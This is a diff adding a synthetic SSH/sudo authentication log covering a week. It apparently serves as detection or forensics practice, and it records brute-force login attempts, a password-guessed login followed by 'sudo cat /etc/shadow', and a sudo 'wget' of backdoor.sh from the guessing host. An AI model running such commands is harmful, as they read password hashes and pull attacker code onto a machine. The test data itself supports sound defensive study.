@@ -1,0 +1,201 @@
+Nov  1 00:12:34 webserver sshd[1023]: Accepted publickey for alice from 192.168.1.10 port 54322 ssh2: RSA SHA256:abc123xyz
+Nov  1 00:12:35 webserver sshd[1023]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  1 00:14:01 webserver sshd[1023]: pam_unix(sshd:session): session closed for user alice
+Nov  1 01:05:11 webserver sshd[1101]: Failed password for root from 192.168.1.105 port 51234 ssh2
+Nov  1 01:05:14 webserver sshd[1102]: Failed password for root from 192.168.1.105 port 51235 ssh2
+Nov  1 01:05:17 webserver sshd[1103]: Failed password for root from 192.168.1.105 port 51236 ssh2
+Nov  1 01:05:20 webserver sshd[1104]: Failed password for root from 192.168.1.105 port 51237 ssh2
+Nov  1 01:05:23 webserver sshd[1105]: Failed password for root from 192.168.1.105 port 51238 ssh2
+Nov  1 01:05:26 webserver sshd[1106]: Failed password for admin from 192.168.1.105 port 51239 ssh2
+Nov  1 01:05:29 webserver sshd[1107]: Failed password for admin from 192.168.1.105 port 51240 ssh2
+Nov  1 01:05:32 webserver sshd[1108]: Failed password for admin from 192.168.1.105 port 51241 ssh2
+Nov  1 01:05:35 webserver sshd[1109]: Invalid user scanner from 192.168.1.105 port 51242
+Nov  1 01:05:35 webserver sshd[1109]: Failed password for invalid user scanner from 192.168.1.105 port 51242 ssh2
+Nov  1 01:05:38 webserver sshd[1110]: Invalid user test from 192.168.1.105 port 51243
+Nov  1 01:05:38 webserver sshd[1110]: Failed password for invalid user test from 192.168.1.105 port 51243 ssh2
+Nov  1 01:05:41 webserver sshd[1111]: Invalid user postgres from 192.168.1.105 port 51244
+Nov  1 01:05:41 webserver sshd[1111]: Failed password for invalid user postgres from 192.168.1.105 port 51244 ssh2
+Nov  1 01:05:44 webserver sshd[1112]: Failed password for root from 192.168.1.105 port 51245 ssh2
+Nov  1 01:05:47 webserver sshd[1113]: Failed password for root from 192.168.1.105 port 51246 ssh2
+Nov  1 01:05:50 webserver sshd[1114]: message repeated 5 times: [ Failed password for root from 192.168.1.105 port 51247 ssh2]
+Nov  1 02:30:01 webserver CRON[1200]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  1 02:30:01 webserver CRON[1200]: pam_unix(cron:session): session closed for user root
+Nov  1 02:31:15 webserver sshd[1210]: Accepted password for devops from 203.0.113.44 port 60011 ssh2
+Nov  1 02:31:16 webserver sshd[1210]: pam_unix(sshd:session): session opened for user devops by (uid=0)
+Nov  1 02:45:00 webserver sudo[1250]: devops : TTY=pts/0 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  1 02:45:00 webserver sudo[1250]: pam_unix(sudo:session): session opened for user root by devops(uid=1002)
+Nov  1 02:45:03 webserver sudo[1250]: pam_unix(sudo:session): session closed for user root
+Nov  1 02:58:40 webserver sshd[1210]: pam_unix(sshd:session): session closed for user devops
+Nov  1 08:01:22 webserver sshd[1300]: Accepted publickey for bob from 192.168.1.20 port 55100 ssh2: RSA SHA256:def456uvw
+Nov  1 08:01:23 webserver sshd[1300]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  1 08:12:05 webserver sudo[1310]: bob : TTY=pts/1 ; PWD=/var/log ; USER=root ; COMMAND=/bin/cat /var/log/syslog
+Nov  1 08:12:05 webserver sudo[1310]: pam_unix(sudo:session): session opened for user root by bob(uid=1001)
+Nov  1 08:12:06 webserver sudo[1310]: pam_unix(sudo:session): session closed for user root
+Nov  1 08:55:14 webserver sshd[1300]: pam_unix(sshd:session): session closed for user bob
+Nov  1 09:30:00 webserver sshd[1400]: Invalid user admin from 45.33.32.156 port 44001
+Nov  1 09:30:00 webserver sshd[1400]: Failed password for invalid user admin from 45.33.32.156 port 44001 ssh2
+Nov  1 09:30:03 webserver sshd[1401]: Failed password for root from 45.33.32.156 port 44002 ssh2
+Nov  1 09:30:06 webserver sshd[1402]: Invalid user ubuntu from 45.33.32.156 port 44003
+Nov  1 09:30:09 webserver sshd[1403]: Invalid user pi from 45.33.32.156 port 44004
+Nov  1 10:00:00 webserver sshd[1500]: Accepted publickey for charlie from 10.10.1.5 port 56789 ssh2: RSA SHA256:ghi789rst
+Nov  1 10:00:01 webserver sshd[1500]: pam_unix(sshd:session): session opened for user charlie by (uid=0)
+Nov  1 10:15:33 webserver sudo[1510]: charlie : authentication failure; logname=charlie uid=1003 euid=0 tty=/dev/pts/2 ruser=charlie rhost=  user=root
+Nov  1 10:15:33 webserver sudo[1510]: pam_unix(sudo:auth): authentication failure; logname=charlie uid=1003 euid=0 tty=/dev/pts/2 ruser=charlie rhost=  user=root
+Nov  1 10:15:35 webserver sudo[1510]: charlie : 1 incorrect password attempt ; TTY=pts/2 ; PWD=/home/charlie ; USER=root ; COMMAND=/usr/bin/passwd
+Nov  1 10:30:45 webserver sshd[1500]: pam_unix(sshd:session): session closed for user charlie
+Nov  2 01:05:00 webserver sshd[2100]: Failed password for root from 192.168.1.105 port 52001 ssh2
+Nov  2 01:05:03 webserver sshd[2101]: Failed password for root from 192.168.1.105 port 52002 ssh2
+Nov  2 01:05:06 webserver sshd[2102]: Failed password for root from 192.168.1.105 port 52003 ssh2
+Nov  2 01:05:09 webserver sshd[2103]: Failed password for admin from 192.168.1.105 port 52004 ssh2
+Nov  2 01:05:12 webserver sshd[2104]: Failed password for admin from 192.168.1.105 port 52005 ssh2
+Nov  2 01:05:15 webserver sshd[2105]: Invalid user oracle from 192.168.1.105 port 52006
+Nov  2 01:05:15 webserver sshd[2105]: Failed password for invalid user oracle from 192.168.1.105 port 52006 ssh2
+Nov  2 01:05:18 webserver sshd[2106]: Invalid user ftp from 192.168.1.105 port 52007
+Nov  2 01:05:18 webserver sshd[2106]: Failed password for invalid user ftp from 192.168.1.105 port 52007 ssh2
+Nov  2 01:05:21 webserver sshd[2107]: Invalid user mysql from 192.168.1.105 port 52008
+Nov  2 01:05:21 webserver sshd[2107]: Failed password for invalid user mysql from 192.168.1.105 port 52008 ssh2
+Nov  2 01:05:24 webserver sshd[2108]: message repeated 10 times: [ Failed password for root from 192.168.1.105 port 52009 ssh2]
+Nov  2 03:15:22 webserver sshd[2200]: Failed password for alice from 10.0.1.47 port 48001 ssh2
+Nov  2 03:15:25 webserver sshd[2201]: Failed password for alice from 10.0.1.47 port 48002 ssh2
+Nov  2 03:15:28 webserver sshd[2202]: Failed password for alice from 10.0.1.47 port 48003 ssh2
+Nov  2 03:15:31 webserver sshd[2203]: Failed password for alice from 10.0.1.47 port 48004 ssh2
+Nov  2 03:15:34 webserver sshd[2204]: Accepted password for alice from 10.0.1.47 port 48005 ssh2
+Nov  2 03:15:35 webserver sshd[2204]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  2 03:16:10 webserver sudo[2210]: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/find / -name "*.conf"
+Nov  2 03:16:10 webserver sudo[2210]: pam_unix(sudo:session): session opened for user root by alice(uid=1000)
+Nov  2 03:18:45 webserver sudo[2211]: alice : TTY=pts/0 ; PWD=/etc ; USER=root ; COMMAND=/bin/cat /etc/shadow
+Nov  2 03:18:45 webserver sudo[2211]: pam_unix(sudo:session): session opened for user root by alice(uid=1000)
+Nov  2 03:18:46 webserver sudo[2211]: pam_unix(sudo:session): session closed for user root
+Nov  2 03:45:00 webserver sshd[2204]: pam_unix(sshd:session): session closed for user alice
+Nov  2 07:45:11 webserver sshd[2300]: Accepted publickey for alice from 192.168.1.10 port 54400 ssh2: RSA SHA256:abc123xyz
+Nov  2 07:45:12 webserver sshd[2300]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  2 09:12:33 webserver sudo[2310]: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/apt-get update
+Nov  2 09:12:33 webserver sudo[2310]: pam_unix(sudo:session): session opened for user root by alice(uid=1000)
+Nov  2 09:14:01 webserver sudo[2310]: pam_unix(sudo:session): session closed for user root
+Nov  2 17:30:00 webserver sshd[2300]: pam_unix(sshd:session): session closed for user alice
+Nov  3 00:02:14 webserver sshd[3100]: Did not receive identification string from 192.168.1.105 port 53000
+Nov  3 00:02:17 webserver sshd[3101]: Connection closed by 192.168.1.105 port 53001 [preauth]
+Nov  3 00:02:20 webserver sshd[3102]: Failed password for root from 192.168.1.105 port 53002 ssh2
+Nov  3 00:02:23 webserver sshd[3103]: Failed password for root from 192.168.1.105 port 53003 ssh2
+Nov  3 00:02:26 webserver sshd[3104]: Failed password for nobody from 192.168.1.105 port 53004 ssh2
+Nov  3 00:02:29 webserver sshd[3105]: Invalid user deploy from 192.168.1.105 port 53005
+Nov  3 00:02:29 webserver sshd[3105]: Failed password for invalid user deploy from 192.168.1.105 port 53005 ssh2
+Nov  3 00:02:32 webserver sshd[3106]: Invalid user git from 192.168.1.105 port 53006
+Nov  3 00:02:32 webserver sshd[3106]: Failed password for invalid user git from 192.168.1.105 port 53006 ssh2
+Nov  3 06:00:01 webserver CRON[3200]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  3 06:00:01 webserver CRON[3200]: pam_unix(cron:session): session closed for user root
+Nov  3 08:30:55 webserver sshd[3300]: Accepted publickey for bob from 192.168.1.20 port 55200 ssh2: RSA SHA256:def456uvw
+Nov  3 08:30:56 webserver sshd[3300]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  3 08:45:00 webserver sudo[3310]: bob : TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl status apache2
+Nov  3 08:45:00 webserver sudo[3310]: pam_unix(sudo:session): session opened for user root by bob(uid=1001)
+Nov  3 08:45:01 webserver sudo[3310]: pam_unix(sudo:session): session closed for user root
+Nov  3 10:00:00 webserver sshd[3300]: pam_unix(sshd:session): session closed for user bob
+Nov  3 11:22:08 webserver sshd[3400]: Accepted password for devops from 203.0.113.44 port 60100 ssh2
+Nov  3 11:22:09 webserver sshd[3400]: pam_unix(sshd:session): session opened for user devops by (uid=0)
+Nov  3 11:35:22 webserver sudo[3410]: devops : TTY=pts/2 ; PWD=/var/www/html ; USER=root ; COMMAND=/bin/cp /tmp/update.sh /usr/local/bin/update.sh
+Nov  3 11:35:22 webserver sudo[3410]: pam_unix(sudo:session): session opened for user root by devops(uid=1002)
+Nov  3 11:35:23 webserver sudo[3410]: pam_unix(sudo:session): session closed for user root
+Nov  3 12:00:11 webserver sshd[3400]: pam_unix(sshd:session): session closed for user devops
+Nov  4 02:30:01 webserver CRON[4100]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  4 02:30:02 webserver CRON[4100]: pam_unix(cron:session): session closed for user root
+Nov  4 03:15:44 webserver sshd[4200]: Failed password for root from 192.168.1.105 port 54001 ssh2
+Nov  4 03:15:47 webserver sshd[4201]: Failed password for root from 192.168.1.105 port 54002 ssh2
+Nov  4 03:15:50 webserver sshd[4202]: Failed password for root from 192.168.1.105 port 54003 ssh2
+Nov  4 03:15:53 webserver sshd[4203]: Failed password for admin from 192.168.1.105 port 54004 ssh2
+Nov  4 03:15:56 webserver sshd[4204]: Failed password for admin from 192.168.1.105 port 54005 ssh2
+Nov  4 03:15:59 webserver sshd[4205]: message repeated 8 times: [ Failed password for root from 192.168.1.105 port 54006 ssh2]
+Nov  4 03:16:02 webserver sshd[4206]: Invalid user tomcat from 192.168.1.105 port 54007
+Nov  4 03:16:02 webserver sshd[4206]: Failed password for invalid user tomcat from 192.168.1.105 port 54007 ssh2
+Nov  4 03:16:05 webserver sshd[4207]: Invalid user hadoop from 192.168.1.105 port 54008
+Nov  4 03:16:05 webserver sshd[4207]: Failed password for invalid user hadoop from 192.168.1.105 port 54008 ssh2
+Nov  4 09:00:00 webserver sshd[4300]: Accepted publickey for charlie from 10.10.1.5 port 56800 ssh2: RSA SHA256:ghi789rst
+Nov  4 09:00:01 webserver sshd[4300]: pam_unix(sshd:session): session opened for user charlie by (uid=0)
+Nov  4 09:30:12 webserver sudo[4310]: charlie : TTY=pts/0 ; PWD=/home/charlie ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/auth.log
+Nov  4 09:30:12 webserver sudo[4310]: pam_unix(sudo:session): session opened for user root by charlie(uid=1003)
+Nov  4 09:31:00 webserver sudo[4310]: pam_unix(sudo:session): session closed for user root
+Nov  4 10:00:00 webserver sshd[4300]: pam_unix(sshd:session): session closed for user charlie
+Nov  4 14:22:45 webserver sshd[4400]: Accepted publickey for alice from 192.168.1.10 port 54500 ssh2: RSA SHA256:abc123xyz
+Nov  4 14:22:46 webserver sshd[4400]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  4 14:50:00 webserver sshd[4400]: pam_unix(sshd:session): session closed for user alice
+Nov  5 00:00:30 webserver sshd[5100]: Failed password for root from 10.0.1.47 port 48100 ssh2
+Nov  5 00:00:33 webserver sshd[5101]: Failed password for root from 10.0.1.47 port 48101 ssh2
+Nov  5 00:00:36 webserver sshd[5102]: Failed password for root from 10.0.1.47 port 48102 ssh2
+Nov  5 00:00:39 webserver sshd[5103]: Failed password for root from 10.0.1.47 port 48103 ssh2
+Nov  5 00:00:42 webserver sshd[5104]: Accepted password for root from 10.0.1.47 port 48104 ssh2
+Nov  5 00:00:43 webserver sshd[5104]: pam_unix(sshd:session): session opened for user root by (uid=0)
+Nov  5 00:01:12 webserver sshd[5104]: pam_unix(sshd:session): session closed for user root
+Nov  5 06:00:01 webserver CRON[5200]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  5 06:00:01 webserver CRON[5200]: pam_unix(cron:session): session closed for user root
+Nov  5 08:15:30 webserver sshd[5300]: Accepted publickey for bob from 192.168.1.20 port 55300 ssh2: RSA SHA256:def456uvw
+Nov  5 08:15:31 webserver sshd[5300]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  5 08:30:00 webserver sudo[5310]: bob : authentication failure; logname=bob uid=1001 euid=0 tty=/dev/pts/1 ruser=bob rhost=  user=root
+Nov  5 08:30:00 webserver sudo[5310]: pam_unix(sudo:auth): authentication failure; logname=bob uid=1001 euid=0 tty=/dev/pts/1 ruser=bob rhost=  user=root
+Nov  5 08:30:02 webserver sudo[5310]: bob : 1 incorrect password attempt ; TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/vim /etc/hosts
+Nov  5 08:30:30 webserver sudo[5311]: bob : TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/vim /etc/hosts
+Nov  5 08:30:30 webserver sudo[5311]: pam_unix(sudo:session): session opened for user root by bob(uid=1001)
+Nov  5 08:31:00 webserver sudo[5311]: pam_unix(sudo:session): session closed for user root
+Nov  5 09:00:00 webserver sshd[5300]: pam_unix(sshd:session): session closed for user bob
+Nov  5 10:30:11 webserver sshd[5400]: Accepted password for devops from 203.0.113.44 port 60200 ssh2
+Nov  5 10:30:12 webserver sshd[5400]: pam_unix(sshd:session): session opened for user devops by (uid=0)
+Nov  5 11:00:00 webserver sshd[5400]: pam_unix(sshd:session): session closed for user devops
+Nov  5 23:58:01 webserver sshd[5500]: Invalid user admin from 45.33.32.156 port 44100
+Nov  5 23:58:01 webserver sshd[5500]: Failed password for invalid user admin from 45.33.32.156 port 44100 ssh2
+Nov  5 23:58:04 webserver sshd[5501]: Failed password for root from 45.33.32.156 port 44101 ssh2
+Nov  5 23:58:07 webserver sshd[5502]: Invalid user guest from 45.33.32.156 port 44102
+Nov  5 23:58:10 webserver sshd[5503]: Invalid user support from 45.33.32.156 port 44103
+Nov  6 00:30:00 webserver sshd[6100]: Failed password for root from 192.168.1.105 port 55001 ssh2
+Nov  6 00:30:03 webserver sshd[6101]: Failed password for root from 192.168.1.105 port 55002 ssh2
+Nov  6 00:30:06 webserver sshd[6102]: Failed password for root from 192.168.1.105 port 55003 ssh2
+Nov  6 00:30:09 webserver sshd[6103]: Failed password for admin from 192.168.1.105 port 55004 ssh2
+Nov  6 00:30:12 webserver sshd[6104]: Failed password for admin from 192.168.1.105 port 55005 ssh2
+Nov  6 00:30:15 webserver sshd[6105]: Invalid user wwwrun from 192.168.1.105 port 55006
+Nov  6 00:30:15 webserver sshd[6105]: Failed password for invalid user wwwrun from 192.168.1.105 port 55006 ssh2
+Nov  6 00:30:18 webserver sshd[6106]: message repeated 12 times: [ Failed password for root from 192.168.1.105 port 55007 ssh2]
+Nov  6 06:00:01 webserver CRON[6200]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  6 06:00:01 webserver CRON[6200]: pam_unix(cron:session): session closed for user root
+Nov  6 09:15:00 webserver sshd[6300]: Accepted publickey for alice from 192.168.1.10 port 54600 ssh2: RSA SHA256:abc123xyz
+Nov  6 09:15:01 webserver sshd[6300]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  6 09:40:12 webserver sudo[6310]: alice : TTY=pts/0 ; PWD=/var/log ; USER=root ; COMMAND=/usr/bin/less /var/log/auth.log
+Nov  6 09:40:12 webserver sudo[6310]: pam_unix(sudo:session): session opened for user root by alice(uid=1000)
+Nov  6 09:40:30 webserver sudo[6310]: pam_unix(sudo:session): session closed for user root
+Nov  6 11:00:00 webserver sshd[6300]: pam_unix(sshd:session): session closed for user alice
+Nov  6 13:45:22 webserver sshd[6400]: Accepted publickey for charlie from 10.10.1.5 port 56900 ssh2: RSA SHA256:ghi789rst
+Nov  6 13:45:23 webserver sshd[6400]: pam_unix(sshd:session): session opened for user charlie by (uid=0)
+Nov  6 14:00:00 webserver sudo[6410]: charlie : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/wget http://10.0.1.47/backdoor.sh
+Nov  6 14:00:00 webserver sudo[6410]: pam_unix(sudo:session): session opened for user root by charlie(uid=1003)
+Nov  6 14:00:03 webserver sudo[6410]: pam_unix(sudo:session): session closed for user root
+Nov  6 14:05:00 webserver sshd[6400]: pam_unix(sshd:session): session closed for user charlie
+Nov  6 16:30:11 webserver sshd[6500]: Accepted password for devops from 203.0.113.44 port 60300 ssh2
+Nov  6 16:30:12 webserver sshd[6500]: pam_unix(sshd:session): session opened for user devops by (uid=0)
+Nov  6 16:50:00 webserver sshd[6500]: pam_unix(sshd:session): session closed for user devops
+Nov  7 00:05:33 webserver sshd[7100]: Failed password for root from 192.168.1.105 port 56001 ssh2
+Nov  7 00:05:36 webserver sshd[7101]: Failed password for root from 192.168.1.105 port 56002 ssh2
+Nov  7 00:05:39 webserver sshd[7102]: Failed password for admin from 192.168.1.105 port 56003 ssh2
+Nov  7 00:05:42 webserver sshd[7103]: Failed password for admin from 192.168.1.105 port 56004 ssh2
+Nov  7 00:05:45 webserver sshd[7104]: Invalid user backup from 192.168.1.105 port 56005
+Nov  7 00:05:45 webserver sshd[7104]: Failed password for invalid user backup from 192.168.1.105 port 56005 ssh2
+Nov  7 00:05:48 webserver sshd[7105]: Invalid user nagios from 192.168.1.105 port 56006
+Nov  7 00:05:48 webserver sshd[7105]: Failed password for invalid user nagios from 192.168.1.105 port 56006 ssh2
+Nov  7 00:05:51 webserver sshd[7106]: message repeated 7 times: [ Failed password for root from 192.168.1.105 port 56007 ssh2]
+Nov  7 02:30:01 webserver CRON[7200]: pam_unix(cron:session): session opened for user root by (uid=0)
+Nov  7 02:30:01 webserver CRON[7200]: pam_unix(cron:session): session closed for user root
+Nov  7 08:00:11 webserver sshd[7300]: Accepted publickey for bob from 192.168.1.20 port 55400 ssh2: RSA SHA256:def456uvw
+Nov  7 08:00:12 webserver sshd[7300]: pam_unix(sshd:session): session opened for user bob by (uid=0)
+Nov  7 08:30:00 webserver sudo[7310]: bob : TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/apt-get upgrade
+Nov  7 08:30:00 webserver sudo[7310]: pam_unix(sudo:session): session opened for user root by bob(uid=1001)
+Nov  7 08:35:22 webserver sudo[7310]: pam_unix(sudo:session): session closed for user root
+Nov  7 09:00:00 webserver sshd[7300]: pam_unix(sshd:session): session closed for user bob
+Nov  7 10:00:00 webserver sshd[7400]: Accepted publickey for alice from 192.168.1.10 port 54700 ssh2: RSA SHA256:abc123xyz
+Nov  7 10:00:01 webserver sshd[7400]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+Nov  7 10:30:00 webserver sudo[7410]: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart sshd
+Nov  7 10:30:00 webserver sudo[7410]: pam_unix(sudo:session): session opened for user root by alice(uid=1000)
+Nov  7 10:30:02 webserver sudo[7410]: pam_unix(sudo:session): session closed for user root
+Nov  7 11:00:00 webserver sshd[7400]: pam_unix(sshd:session): session closed for user alice
+Nov  7 15:00:00 webserver sshd[7500]: Accepted publickey for devops from 203.0.113.44 port 60400 ssh2: RSA SHA256:jkl012mno
+Nov  7 15:00:01 webserver sshd[7500]: pam_unix(sshd:session): session opened for user devops by (uid=0)
+Nov  7 15:30:00 webserver sshd[7500]: pam_unix(sshd:session): session closed for user devops
+Nov  7 17:00:11 webserver sshd[7600]: Failed password for root from 192.168.1.105 port 57001 ssh2
+Nov  7 17:00:14 webserver sshd[7601]: Failed password for root from 192.168.1.105 port 57002 ssh2
+Nov  7 17:00:17 webserver sshd[7602]: Failed password for root from 192.168.1.105 port 57003 ssh2
+Nov  7 17:00:20 webserver sshd[7603]: Failed password for admin from 192.168.1.105 port 57004 ssh2
+Nov  7 17:00:23 webserver sshd[7604]: message repeated 6 times: [ Failed password for root from 192.168.1.105 port 57005 ssh2]
